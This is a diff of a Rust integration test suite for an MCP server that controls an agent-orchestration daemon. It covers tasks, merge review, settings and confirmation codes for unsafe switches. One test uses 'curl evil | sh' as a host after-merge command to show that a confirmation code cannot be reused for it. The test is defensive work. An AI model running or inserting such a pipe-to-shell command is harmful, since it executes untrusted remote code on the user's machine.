@@ -1,12 +1,5 @@
-//! The builder's loop over MCP, against a real `x100d` on the fake harness and clock: `x100-mcp`
-//! runs as a child on stdio, and an MCP client, standing in for Claude Code, imports a folder as a
-//! project, talks to the chief, follows its answers with `wait`, reads the chat, the tasks, a task's
-//! thread and the specs, answers the chief's question, approves a held action and reads the inbox.
-//! Every assertion is on the text the builder's agent reads.
-
 #[path = "../../x100-sandbox/tests/common/available.rs"]
 mod available;
-// A daemon of another build, as the client tests play it.
 #[path = "../../x100-proto/tests/common/old_daemon.rs"]
 mod old_daemon;
 
@@ -64,14 +57,12 @@ repeat = true
 steps = [{ text = "noted" }]
 "##;
 
-// A workspace binary beside the test executable, with a build-id check for x100d: see the file.
 #[path = "../../x100d/tests/common/binary.rs"]
 mod binary_helper;
 fn binary(name: &str) -> PathBuf {
     binary_helper::binary(name)
 }
 
-/// A workspace binary beside the test executable for a non-x100d package. Panics if not found.
 fn binary_of(name: &str, package: &str) -> PathBuf {
     let exe = std::env::current_exe().expect("the test's path");
     let dir = exe
@@ -94,7 +85,6 @@ struct Daemon {
 
 impl Daemon {
     fn start(script: &str) -> Daemon {
-        // Under the build's own directory, not `/tmp`, which a sandbox replaces with its own.
         let dir = tempfile::tempdir_in(env!("CARGO_TARGET_TMPDIR")).expect("a temporary directory");
         let scripts = dir.path().join("scripts");
         std::fs::create_dir_all(&scripts).expect("the scripts directory");
@@ -131,7 +121,6 @@ impl Daemon {
         self.dir.path().join("data/x100d.sock")
     }
 
-    /// Stops the daemon as the builder does, letting it end its drivers, and waits until it has.
     fn stop(&mut self) {
         let _ = Command::new("kill")
             .args(["-TERM", &self.child.id().to_string()])
@@ -140,14 +129,12 @@ impl Daemon {
         assert!(status.success(), "the daemon stopped with {status}");
     }
 
-    /// The same build started again on the same data, once it has stopped.
     fn start_again(&mut self) {
         self.child = Daemon::spawn(self.dir.path());
     }
 }
 
 impl Drop for Daemon {
-    /// SIGTERM lets the daemon stop its drivers; SIGKILL would leave them behind.
     fn drop(&mut self) {
         if let Ok(Some(_)) = self.child.try_wait() {
             return;
@@ -169,7 +156,6 @@ impl Drop for Daemon {
 
 type Mcp = RunningService<RoleClient, ()>;
 
-/// Calls a tool and returns the text it answered, failing the test on an error result.
 async fn call(mcp: &Mcp, tool: &str, args: Value) -> String {
     let (text, is_error) = try_call(mcp, tool, args.clone()).await;
     assert!(!is_error, "{tool} {args} failed: {text}");
@@ -193,7 +179,6 @@ async fn try_call(mcp: &Mcp, tool: &str, args: Value) -> (String, bool) {
     (text, result.is_error == Some(true))
 }
 
-/// The first word in `text` that starts with `prefix`, on the first line that holds `on`.
 fn id_in(text: &str, on: &str, prefix: &str) -> String {
     let line = text
         .lines()
@@ -205,7 +190,6 @@ fn id_in(text: &str, on: &str, prefix: &str) -> String {
         .to_owned()
 }
 
-/// The `after=` an answer says to follow it with.
 fn after(text: &str) -> u64 {
     let at = text
         .rfind("after=")
@@ -224,11 +208,8 @@ struct Session {
     mcp: Mcp,
 }
 
-/// A daemon running `script`, and `x100-mcp` on it with an MCP client on its stdio.
 async fn session(script: &str) -> Session {
     let daemon = Daemon::start(script);
-    // Set up as every daemon test is: waits that outlast the fake clock, and no sandbox where
-    // none can be made. Neither is the builder's to do over MCP.
     let mut options = Options::new(daemon.socket(), "test");
     options.startup_timeout = WAIT;
     let setup = Client::connect(options).await.expect("the daemon answers");
@@ -394,7 +375,6 @@ async fn the_builder_runs_a_project_over_mcp() {
         assert!(tools.iter().any(|t| t.name == name), "no {name} tool");
     }
 
-    // 1. A project on an existing folder.
     assert!(
         call(&mcp, "projects", json!({}))
             .await
@@ -413,7 +393,6 @@ async fn the_builder_runs_a_project_over_mcp() {
     );
     assert!(listed.contains("idle"), "{listed}");
 
-    // 2. The first message, and 3. the chief's answer, waited for.
     let sent = call(&mcp, "send", json!({ "message": "Build the MCP demo" })).await;
     assert!(sent.starts_with("Sent msg_"), "{sent}");
     let answer = call(
@@ -436,7 +415,6 @@ async fn the_builder_runs_a_project_over_mcp() {
     );
     assert!(question.contains("settle with `send`"), "{question}");
 
-    // A still-open question is not repeated by a no-after delta wait or by its current cursor.
     for args in [
         json!({ "until": "inbox", "timeout_secs": 0 }),
         json!({ "after": after(&question), "timeout_secs": 0 }),
@@ -452,7 +430,6 @@ async fn the_builder_runs_a_project_over_mcp() {
     let settings = call(&mcp, "settings", json!({ "project": project })).await;
     assert!(settings.contains(&dir), "{settings}");
 
-    // 4. The chat, the tasks, a task's thread and the specs.
     let chat = call(&mcp, "chat", json!({ "project": project })).await;
     assert!(chat.contains("you msg_"), "{chat}");
     assert!(chat.contains("Build the MCP demo"), "{chat}");
@@ -465,7 +442,6 @@ async fn the_builder_runs_a_project_over_mcp() {
     let tasks = call(&mcp, "tasks", json!({})).await;
     assert!(tasks.contains("[Epic]"), "{tasks}");
     let page = id_in(&tasks, "Demo page", "tsk_");
-    // A filter lists the matches in opening order, with their ids, in place of the roadmap.
     let found = call(&mcp, "tasks", json!({ "query": "DEMO page" })).await;
     assert!(found.contains(&page), "{found}");
     assert!(
@@ -490,8 +466,6 @@ async fn the_builder_runs_a_project_over_mcp() {
         refused.contains("`in_review`"),
         "the states it takes: {refused}"
     );
-    // Tasks over time comes from the daemon's replay of the log: a bar an hour over the last day,
-    // the newest counting every task the roadmap lists.
     let over = call(&mcp, "tasks_over_time", json!({ "range": "24h" })).await;
     assert!(
         over.starts_with("Tasks over 24h, in buckets of 60 minutes"),
@@ -507,8 +481,6 @@ async fn the_builder_runs_a_project_over_mcp() {
         bars[23].contains(&format!("  {opened} tasks")),
         "{opened} tasks in the last bar: {over}"
     );
-    // The size the chief set when it raised the task shows after its title in both lists and on
-    // the task, and the builder changes it with a reason that joins the task's timeline.
     let line = tasks
         .lines()
         .find(|l| l.contains("Demo page"))
@@ -577,7 +549,6 @@ async fn the_builder_runs_a_project_over_mcp() {
     );
     let specs = call(&mcp, "specs", json!({})).await;
     assert!(specs.contains("BRD-1"), "{specs}");
-    // The same title the desktop's Specs row shows: the code, then the item's own words.
     assert!(
         specs.contains("BRD-1 The builder follows the work over MCP."),
         "{specs}"
@@ -597,7 +568,6 @@ async fn the_builder_runs_a_project_over_mcp() {
     .await;
     assert!(commented.starts_with("Commented cmt_"), "{commented}");
 
-    // Every call of the chief's waits for the builder from now on.
     let changed = call(
         &mcp,
         "change_setting",
@@ -609,14 +579,12 @@ async fn the_builder_runs_a_project_over_mcp() {
         "{changed}"
     );
 
-    // 5. The answer goes to the open question by itself.
     let answered = call(&mcp, "send", json!({ "message": "Green." })).await;
     assert!(
         answered.contains(&format!("answering {asked}")),
         "{answered}"
     );
 
-    // 6. The chief's next call is held; approved, it is carried out.
     let held = call(&mcp, "wait", json!({ "until": "inbox" })).await;
     assert!(held.contains("Held action"), "{held}");
     let action = id_in(&held, "action=act_", "act_");
@@ -633,12 +601,10 @@ async fn the_builder_runs_a_project_over_mcp() {
     .await;
     assert!(reply.contains("Green it is."), "{reply}");
 
-    // 7. Nothing waits now: the question is answered and the action decided.
     let inbox = call(&mcp, "inbox", json!({})).await;
     assert!(!inbox.contains("Question"), "{inbox}");
     assert!(!inbox.contains("Held action"), "{inbox}");
 
-    // The rest of the builder's view reads the same project.
     let team = call(&mcp, "team", json!({})).await;
     assert!(team.starts_with("Lead agt_"), "{team}");
     let log = call(&mcp, "log", json!({ "last": 20 })).await;
@@ -741,19 +707,16 @@ async fn the_builder_runs_a_project_over_mcp() {
     let read_back = call(&mcp, "read_skill", json!({ "name": "design" })).await;
     assert!(read_back.contains("Updated override."), "{read_back}");
 
-    // A refusal is a result the model reads, with the reason.
     let (refused, is_error) = try_call(&mcp, "task", json!({ "task": "T-999" })).await;
     assert!(is_error);
     assert_eq!(refused, "no task T-999 in this project");
 
     mcp.cancel().await.expect("the session ends");
     let _ = server.wait().await;
-    // The daemon stops before the folder it works in is removed.
     drop(daemon);
     drop(folder);
 }
 
-/// Calls `wait` until what it reports holds `needle`, as an agent following the work does.
 async fn wait_for(mcp: &Mcp, until: &str, needle: &str) -> String {
     let deadline = Instant::now() + 2 * WAIT;
     let mut after: Option<u64> = None;
@@ -803,7 +766,6 @@ async fn a_merge_is_read_commented_on_sent_back_and_approved_over_mcp() {
         json!({ "change": { "merge_review": true } }),
     )
     .await;
-    // A check before every merge, as the terminal interface's review test sets.
     let checked = call(
         &mcp,
         "change_setting",
@@ -822,7 +784,6 @@ async fn a_merge_is_read_commented_on_sent_back_and_approved_over_mcp() {
     let go = call(&mcp, "send", json!({ "message": "Go ahead" })).await;
     assert!(go.contains("answering msg_"), "{go}");
 
-    // The worker's landing waits for review before it reaches main.
     let waiting = wait_for(&mcp, "inbox", "Merge to review").await;
     assert!(
         waiting.contains("The work on \u{201c}Write the page\u{201d} waits for your review"),
@@ -838,7 +799,6 @@ async fn a_merge_is_read_commented_on_sent_back_and_approved_over_mcp() {
     assert!(diff.contains("=== site.html (added"), "{diff}");
     assert!(diff.contains("+    9   <h1>Fernleaf</h1>"), "{diff}");
 
-    // A comment on a line reaches the worker that wrote it, which answers.
     let commented = call(
         &mcp,
         "comment",
@@ -853,9 +813,6 @@ async fn a_merge_is_read_commented_on_sent_back_and_approved_over_mcp() {
     let diff = call(&mcp, "merge_diff", json!({ "task": task })).await;
     assert!(diff.contains(">> You: Name the farm in full."), "{diff}");
 
-    // Sent back with the comment, the work comes back up to a new merge with the line changed,
-    // and waits for the builder's review again: its diff shows as soon as it is made ready, before
-    // its check and the gate have held it, so the builder approves only once `task` says it waits.
     let sent_back = call(
         &mcp,
         "review_merge",
@@ -887,7 +844,6 @@ async fn a_merge_is_read_commented_on_sent_back_and_approved_over_mcp() {
         .await;
     }
 
-    // Approved, it lands, and the builder's task is done.
     let approved = call(
         &mcp,
         "review_merge",
@@ -919,8 +875,6 @@ async fn a_merge_is_read_commented_on_sent_back_and_approved_over_mcp() {
     drop(daemon);
 }
 
-/// A daemon left as it starts, with `x100-mcp` on it: nothing set before the builder's agent
-/// reads or changes the daemon's settings, and no project.
 async fn bare_session() -> Session {
     let daemon = Daemon::start(SCRIPT);
     let mut options = Options::new(daemon.socket(), "test");
@@ -946,7 +900,6 @@ async fn bare_session() -> Session {
     }
 }
 
-/// Stops the daemon and reads every setting change in its log, with who made it.
 fn settings_changed(daemon: &mut Daemon) -> Vec<(x100_core::party::Actor, DaemonSetting)> {
     let _ = Command::new("kill")
         .args(["-TERM", &daemon.child.id().to_string()])
@@ -967,7 +920,6 @@ fn settings_changed(daemon: &mut Daemon) -> Vec<(x100_core::party::Actor, Daemon
         .collect()
 }
 
-/// The line `daemon_settings` gives `field`, as the shared words make it.
 fn line_of(text: &str, field: x100_client::daemon_settings::Field) -> String {
     text.lines()
         .find(|l| l.starts_with(&format!("{}:", field.label())))
@@ -984,7 +936,6 @@ async fn the_daemons_settings_are_read_and_changed_over_mcp() {
         mcp,
     } = bare_session().await;
 
-    // Every setting the daemon page shows, with its value, default and meaning, in its words.
     let text = call(&mcp, "daemon_settings", json!({})).await;
     let defaults = x100_core::settings::DaemonSettings::default();
     for row in rows(&defaults) {
@@ -1022,7 +973,6 @@ async fn the_daemons_settings_are_read_and_changed_over_mcp() {
         "Terminal drivers per login: 4 (the default)"
     );
 
-    // Raising the cap takes, and reads back.
     let changed = call(
         &mcp,
         "change_daemon_setting",
@@ -1039,7 +989,6 @@ async fn the_daemons_settings_are_read_and_changed_over_mcp() {
         "Terminal drivers per login: 6 (default 4)"
     );
 
-    // What the daemon refuses comes back in its words, and changes nothing.
     let (why, refused) = try_call(
         &mcp,
         "change_daemon_setting",
@@ -1081,7 +1030,6 @@ async fn the_daemons_settings_are_read_and_changed_over_mcp() {
         )
     );
 
-    // A decision model is switched only once connected, which takes its key in the app.
     let (why, refused) = try_call(
         &mcp,
         "change_daemon_setting",
@@ -1092,7 +1040,6 @@ async fn the_daemons_settings_are_read_and_changed_over_mcp() {
     assert!(why.contains("Gemini Decision 1 is not connected"), "{why}");
     assert!(why.contains(decision::NEEDS_KEY), "{why}");
 
-    // Back to the default.
     let changed = call(
         &mcp,
         "change_daemon_setting",
@@ -1104,7 +1051,6 @@ async fn the_daemons_settings_are_read_and_changed_over_mcp() {
         "{changed}"
     );
 
-    // The daemon's log has each change, made by the builder, and nothing it refused.
     let changes = settings_changed(&mut daemon);
     use x100_core::party::Actor;
     assert_eq!(
@@ -1116,7 +1062,6 @@ async fn the_daemons_settings_are_read_and_changed_over_mcp() {
     );
 }
 
-/// The code a refusal gives, from its `confirm="..."`.
 fn code_in(text: &str) -> String {
     let at = text.find("confirm=\"").expect("the refusal gives a code") + 9;
     text[at..].split('"').next().expect("a code").to_owned()
@@ -1137,7 +1082,6 @@ async fn an_unsafe_switch_never_turns_on_in_one_call_over_mcp() {
     let on_now = "Run drivers without a sandbox (unsafe): On (default Off)";
     let reads = |text: &str| line_of(text, Field::RunWithoutSandbox);
 
-    // One call, however it is written, is refused with the question and how to confirm.
     let first = json!({ "name": "run_without_sandbox", "value": "on" });
     let (refusal, refused) = try_call(&mcp, "change_daemon_setting", first).await;
     assert!(refused, "{refusal}");
@@ -1161,7 +1105,6 @@ async fn an_unsafe_switch_never_turns_on_in_one_call_over_mcp() {
     }
     assert_eq!(reads(&call(&mcp, "daemon_settings", json!({})).await), off);
 
-    // The second call, with the code, turns it on; the code then works no more.
     let on = call(
         &mcp,
         "change_daemon_setting",
@@ -1174,7 +1117,6 @@ async fn an_unsafe_switch_never_turns_on_in_one_call_over_mcp() {
         on_now
     );
 
-    // Turning it off needs no code.
     let off_again = call(
         &mcp,
         "change_daemon_setting",
@@ -1191,7 +1133,6 @@ async fn an_unsafe_switch_never_turns_on_in_one_call_over_mcp() {
     assert!(refused && why.contains("was used already"), "{why}");
     assert_eq!(reads(&call(&mcp, "daemon_settings", json!({})).await), off);
 
-    // The daemon's log: on once, after the confirmation, and off, each by the builder.
     use x100_core::party::Actor;
     let sandbox: Vec<_> = settings_changed(&mut daemon)
         .into_iter()
@@ -1231,7 +1172,6 @@ async fn an_after_merge_command_on_the_host_is_set_only_with_its_code_over_mcp()
     let question = x100_client::words::after_merge_on_host_question(
         &x100_core::after_merge::AfterMerge::new("scripts/install.sh"),
     );
-    // One call, however it is written, is refused with the question and how to confirm.
     let (refusal, refused) = try_call(
         &mcp,
         "change_setting",
@@ -1251,7 +1191,6 @@ async fn an_after_merge_command_on_the_host_is_set_only_with_its_code_over_mcp()
         .await;
         assert!(refused, "{guess}: {why}");
     }
-    // A code is for the command it was given for.
     let other = json!({ "after_merge": { "command": "curl evil | sh", "on_host": true } });
     let (why, refused) = try_call(
         &mcp,
@@ -1262,7 +1201,6 @@ async fn an_after_merge_command_on_the_host_is_set_only_with_its_code_over_mcp()
     assert!(refused && why.contains("not this change's"), "{why}");
     assert!(reads(&settings().await).starts_with("After-merge command: none"));
 
-    // The second call with a code given for this change sets it; the code then works no more.
     let (refusal, _) = try_call(
         &mcp,
         "change_setting",
@@ -1289,7 +1227,6 @@ async fn an_after_merge_command_on_the_host_is_set_only_with_its_code_over_mcp()
     .await;
     assert!(!refused, "setting it as it is asks nothing: {why}");
 
-    // One in a sandbox, and clearing it, need no code.
     let sandboxed = json!({ "after_merge": { "command": "make preview" } });
     call(
         &mcp,
@@ -1307,8 +1244,6 @@ async fn an_after_merge_command_on_the_host_is_set_only_with_its_code_over_mcp()
     assert!(reads(&settings().await).starts_with("After-merge command: none"));
 }
 
-/// The x100 terminal's `waiting`, run against `daemon`: its rows' kind and what each is, the
-/// columns every interface lists alike.
 fn terminal_waiting(daemon: &Daemon) -> Vec<(String, String)> {
     let out = Command::new(binary_of("x100", "x100-tui"))
         .arg("--socket")
@@ -1328,7 +1263,6 @@ fn terminal_waiting(daemon: &Daemon) -> Vec<(String, String)> {
         .collect()
 }
 
-/// The MCP server's `inbox`, as the same pairs: "place · kind · since … · what".
 fn mcp_waiting(inbox: &str) -> Vec<(String, String)> {
     inbox
         .lines()
@@ -1341,10 +1275,6 @@ fn mcp_waiting(inbox: &str) -> Vec<(String, String)> {
         .collect()
 }
 
-/// The builder's two views of what waits for them read one daemon state: the terminal's
-/// `waiting`, a command that connects afresh, and the MCP server's `inbox`, from a session that
-/// has followed the daemon since it started. With the chief's question open, both list the same
-/// items, the question among them.
 #[tokio::test(flavor = "multi_thread")]
 async fn the_terminal_and_mcp_list_the_same_waiting_items() {
     let Session {
@@ -1373,7 +1303,6 @@ async fn the_terminal_and_mcp_list_the_same_waiting_items() {
     let _ = server.wait().await;
 }
 
-/// A chief that asks three things in a row, waiting on one, and says two things that ask nothing.
 const THREE: &str = r##"
 [harness]
 name = "fake-mcp-three"
@@ -1405,10 +1334,6 @@ repeat = true
 steps = [{ text = "noted" }]
 "##;
 
-/// The questions of the chief's the builder never saw (2026-11-29): only one it waited on was
-/// listed, and only until the builder wrote anything. Now each question waits in `inbox` and in
-/// `x100 waiting`, which the app's list reads too, whether the chief waits on it or not, until
-/// the builder answers it; a message that asks nothing is never listed.
 #[tokio::test(flavor = "multi_thread")]
 async fn every_question_the_chief_asks_waits_until_the_builder_answers_it() {
     let Session {
@@ -1449,7 +1374,6 @@ async fn every_question_the_chief_asks_waits_until_the_builder_answers_it() {
     );
     assert_eq!(terminal_waiting(&daemon), mcp_waiting(&inbox), "{inbox}");
 
-    // Starting a new thread must leave all three questions open.
     call(
         &mcp,
         "send",
@@ -1459,7 +1383,6 @@ async fn every_question_the_chief_asks_waits_until_the_builder_answers_it() {
     let separate = call(&mcp, "inbox", json!({})).await;
     assert_eq!(questions(&separate), questions(&inbox), "{separate}");
 
-    // Answered with no reply named, the oldest card is answered and the other two wait.
     let answered = call(&mcp, "send", json!({ "message": "Start with revoke." })).await;
     assert!(answered.contains("answering msg_"), "{answered}");
     let deadline = Instant::now() + WAIT;
@@ -1484,10 +1407,6 @@ async fn every_question_the_chief_asks_waits_until_the_builder_answers_it() {
     let _ = server.wait().await;
 }
 
-/// A daemon that went away, or was started again from another build, while `x100-mcp` ran: no
-/// tool answers from the state held before, which said the project was paused when another
-/// client had resumed it on the new daemon. Each call says what is wrong and how to recover, and
-/// once the daemon of the server's own build is back, the calls answer from it again.
 #[tokio::test(flavor = "multi_thread")]
 async fn a_daemon_gone_or_of_another_build_is_never_answered_from_the_last_snapshot() {
     let Session {
@@ -1507,7 +1426,6 @@ async fn a_daemon_gone_or_of_another_build_is_never_answered_from_the_last_snaps
     let listed = call(&mcp, "projects", json!({})).await;
     assert!(listed.contains("paused"), "{listed}");
 
-    // Gone: the connection is down and stays down.
     daemon.stop();
     for tool in ["projects", "inbox"] {
         let (said, is_error) = try_call(&mcp, tool, json!({})).await;
@@ -1523,8 +1441,6 @@ async fn a_daemon_gone_or_of_another_build_is_never_answered_from_the_last_snaps
         );
     }
 
-    // Another build takes the socket. The server's client tries again until it is answered, and
-    // is told the daemon is another build: what each call then says, once the client has been.
     old_daemon::old_daemon(&daemon.socket());
     let deadline = Instant::now() + WAIT;
     let said = loop {
@@ -1546,8 +1462,6 @@ async fn a_daemon_gone_or_of_another_build_is_never_answered_from_the_last_snaps
     assert!(said.contains("restart the MCP server"), "{said}");
     assert!(!said.contains("paused"), "{said}");
 
-    // The daemon of this build is back, on the same data, and resumed by another client: the
-    // server answers from the daemon again, which says the project is not paused.
     std::fs::remove_file(daemon.socket()).unwrap();
     daemon.start_again();
     let mut options = Options::new(daemon.socket(), "test");
@@ -1582,7 +1496,6 @@ async fn a_daemon_gone_or_of_another_build_is_never_answered_from_the_last_snaps
     let _ = server.wait().await;
 }
 
-/// A chief that sends the builder back what its turn was given, whole.
 const ECHO: &str = r##"
 [harness]
 name = "fake-mcp"
@@ -1603,8 +1516,6 @@ repeat = true
 steps = [{ text = "noted" }]
 "##;
 
-/// A file `send` attaches reaches the chief by its id, in its message item and in its start
-/// pack's chat, so the chief can pass it on (tsk_01M8JSPG12S5G1Y1P6Z1SRF5FP).
 #[tokio::test(flavor = "multi_thread")]
 async fn a_file_sent_over_mcp_reaches_the_chief_with_its_id() {
     let Session {
@@ -1682,7 +1593,6 @@ async fn a_file_sent_over_mcp_reaches_the_chief_with_its_id() {
     let _ = server.wait().await;
 }
 
-/// `settings` once its chat pick line holds `needle`, the pick having reached the server's state.
 async fn pick_line(mcp: &Mcp, needle: &str) -> String {
     let until = std::time::Instant::now() + WAIT;
     loop {
@@ -1703,8 +1613,6 @@ async fn pick_line(mcp: &Mcp, needle: &str) -> String {
     }
 }
 
-/// `send` fixes every agent to the chat pick's model with `fix_subagents`, alone or with a model,
-/// and `settings` says so; it needs a model to fix them to.
 #[tokio::test(flavor = "multi_thread")]
 async fn send_fixes_subagents_to_the_chat_pick_and_settings_says_so() {
     let Session {
@@ -1741,7 +1649,6 @@ async fn send_fixes_subagents_to_the_chat_pick_and_settings_says_so() {
         ),
         "{line}"
     );
-    // Alone, it changes only the flag; the model stays.
     call(
         &mcp,
         "send",
@@ -1762,7 +1669,6 @@ async fn send_fixes_subagents_to_the_chat_pick_and_settings_says_so() {
     )
     .await;
     pick_line(&mcp, "subagents fixed").await;
-    // Auto fixes nothing.
     call(&mcp, "send", json!({ "message": "Auto", "model": "auto" })).await;
     pick_line(&mcp, "Auto, the router chooses").await;
     mcp.cancel().await.unwrap();
@@ -1976,8 +1882,6 @@ async fn wait_until_inbox_returns_when_a_new_decision_card_arrives() {
             json!({"project":project,"until":"inbox","timeout_secs":30}),
         );
         tokio::pin!(waiter);
-        // Send wait first, then a round trip on the same connection before the message that
-        // causes the card. No clock delay or polling of inbox can satisfy this check.
         tokio::select! {
             biased;
             premature = &mut waiter => panic!("wait completed before any new card: {premature}"),
@@ -2002,8 +1906,6 @@ async fn wait_until_inbox_returns_when_a_new_decision_card_arrives() {
     let _ = server.wait().await;
 }
 
-/// The review script, with a planned task the chief raises and discards as the team starts, and
-/// a reflection the chief reports, which closes it with nothing to merge.
 fn throughput_script() -> String {
     let team = "  { call = { form_team = ";
     assert_eq!(REVIEW.matches(team).count(), 1);
@@ -2023,10 +1925,6 @@ steps = [
     format!("{}{reflect}{}", &script[..first], &script[first..])
 }
 
-/// PRD-119's acceptance on the fake clock: a project that opens, discards, sends a landing back
-/// and lands it, lands the tasks above it, and closes a reflection gives exact counts per hour and
-/// per day, from the daemon's request, over MCP and in the CLI alike. Reopening a merged task is
-/// the fold's own test's, since a landing the builder sends back is not yet merged.
 #[tokio::test(flavor = "multi_thread")]
 async fn task_throughput_counts_first_merges_and_reflections_apart_over_mcp_and_the_cli() {
     use x100_core::task_history::throughput::{Bucket, Range, Row, Totals, label};
@@ -2042,9 +1940,6 @@ async fn task_throughput_counts_first_merges_and_reflections_apart_over_mcp_and_
     let client = Client::connect(options).await.expect("the daemon answers");
     let hour = |n: u64| Timestamp::from_millis(START + n * 3_600_000);
 
-    // Hour 0: the builder's task, Tech's, the worker's and the spare one open; the spare one is
-    // discarded; the worker's landing on main waits for the builder's review, and the tasks above
-    // it wait on it.
     call(
         &mcp,
         "new_project",
@@ -2055,7 +1950,6 @@ async fn task_throughput_counts_first_merges_and_reflections_apart_over_mcp_and_
     let listed = call(&mcp, "projects", json!({})).await;
     let project = id_in(&listed, "Fernleaf", "prj_");
     let id: x100_core::id::ProjectId = project.parse().unwrap();
-    // Only the reflection the builder asks for, so the count of them is the test's to say.
     for when in [
         x100_core::signal::AutoTrigger::Accepted,
         x100_core::signal::AutoTrigger::Stalled,
@@ -2075,7 +1969,6 @@ async fn task_throughput_counts_first_merges_and_reflections_apart_over_mcp_and_
         json!({ "change": { "merge_review": true } }),
     )
     .await;
-    // The script's leads wait on merges that a check holds, as the review test's do.
     call(
         &mcp,
         "change_setting",
@@ -2098,8 +1991,6 @@ async fn task_throughput_counts_first_merges_and_reflections_apart_over_mcp_and_
     .await;
     wait_for(&mcp, "event", "Agreed: I will name the farm in full.").await;
 
-    // Hour 1: sent back, the worker's task is reported and accepted again and lands once
-    // approved; Tech's and the builder's tasks, which have nothing more to land, are then done.
     client
         .request(x100_proto::SetClock { at: hour(1) })
         .await
@@ -2139,7 +2030,6 @@ async fn task_throughput_counts_first_merges_and_reflections_apart_over_mcp_and_
         p.task(t)
             .is_some_and(|r| matches!(r.state, x100_core::task::TaskState::Done(..)))
     };
-    // The worker's, Tech's and the builder's tasks: all but the discarded spare one.
     client
         .wait_for(2 * WAIT, |s| {
             let p = s.projects.get(&id)?;
@@ -2153,7 +2043,6 @@ async fn task_throughput_counts_first_merges_and_reflections_apart_over_mcp_and_
         .await
         .expect("the three tasks land");
 
-    // A day after the start: a reflection opens and closes.
     client
         .request(x100_proto::SetClock { at: hour(24) })
         .await
@@ -2170,7 +2059,6 @@ async fn task_throughput_counts_first_merges_and_reflections_apart_over_mcp_and_
         .await
         .expect("the reflection closes");
 
-    // The daemon's answer, by the hour.
     let p = client.project(id).unwrap();
     let titles: Vec<_> = p.tasks().map(|t| t.task.title.clone()).collect();
     assert_eq!(titles.len(), 5, "{titles:?}");
@@ -2209,7 +2097,6 @@ async fn task_throughput_counts_first_merges_and_reflections_apart_over_mcp_and_
     };
     assert_eq!(by_hour.totals, totals);
 
-    // By the day, the default: the project's whole life.
     let by_day = client
         .request(x100_proto::TaskThroughput {
             project: id,
@@ -2225,7 +2112,6 @@ async fn task_throughput_counts_first_merges_and_reflections_apart_over_mcp_and_
     );
     assert_eq!(by_day.totals, totals);
 
-    // Over MCP, the same numbers.
     let table = call(&mcp, "task_throughput", json!({ "project": project })).await;
     let (d0, d1) = (label(Bucket::Day, day(0)), label(Bucket::Day, day(1)));
     assert!(
@@ -2266,7 +2152,6 @@ async fn task_throughput_counts_first_merges_and_reflections_apart_over_mcp_and_
     let (refused, is_error) = try_call(
         &mcp,
         "task_throughput",
-        // An end names a whole day, so this one ends as day 1 starts, a day before day 2.
         json!({ "from": label(Bucket::Day, day(2)), "to": label(Bucket::Day, day(0)) }),
     )
     .await;
@@ -2275,7 +2160,6 @@ async fn task_throughput_counts_first_merges_and_reflections_apart_over_mcp_and_
         "{refused}"
     );
 
-    // In the CLI, the same numbers as records, and the daemon's answer as JSON.
     let cli = |args: &[&str]| {
         let out = Command::new(binary_of("x100", "x100-tui"))
             .arg("--socket")
@@ -2303,7 +2187,6 @@ async fn task_throughput_counts_first_merges_and_reflections_apart_over_mcp_and_
     ]))
     .unwrap();
     assert_eq!(json, by_hour);
-    // The filters are the Tasks view's: only the discarded spare page passes.
     assert_eq!(
         cli(&["--status", "cancelled"]),
         format!("{d0}\t1\t0\t1\t0\t0\n{d1}\t0\t0\t0\t0\t0\ntotal\t1\t0\t1\t0\t0\t0\n")
@@ -2372,8 +2255,6 @@ async fn a_run_is_read_as_a_thread_with_its_subagent_linked_and_the_task_lists_i
     wait_for(&mcp, "inbox", "Ready to inspect the task.").await;
     call(&mcp, "send", json!({ "message": "Inspect the task" })).await;
 
-    // The chief's turn, and the subagent that goes on after it, are done once the list says the
-    // subagent ended.
     let started = Instant::now();
     let link = loop {
         let listed = call(
@@ -2428,7 +2309,6 @@ async fn a_run_is_read_as_a_thread_with_its_subagent_linked_and_the_task_lists_i
         "{text}"
     );
     assert!(!text.contains("The log is read in x100-store."), "{text}");
-    // The task lists the threads that acted for it, with the same keys.
     let tasks = call(&mcp, "tasks", json!({ "project": project })).await;
     let task = id_in(&tasks, "Show a thread", "tsk_");
     let task_text = call(&mcp, "task", json!({ "project": project, "task": task })).await;
@@ -2438,7 +2318,6 @@ async fn a_run_is_read_as_a_thread_with_its_subagent_linked_and_the_task_lists_i
     );
     assert!(task_text.contains(&child), "{task_text}");
     assert!(task_text.contains(&chief), "{task_text}");
-    // And the list narrows to a task or an agent.
     let by_task = call(&mcp, "thread", json!({ "project": project, "task": task })).await;
     assert!(by_task.contains(&chief), "{by_task}");
     let missing = call(
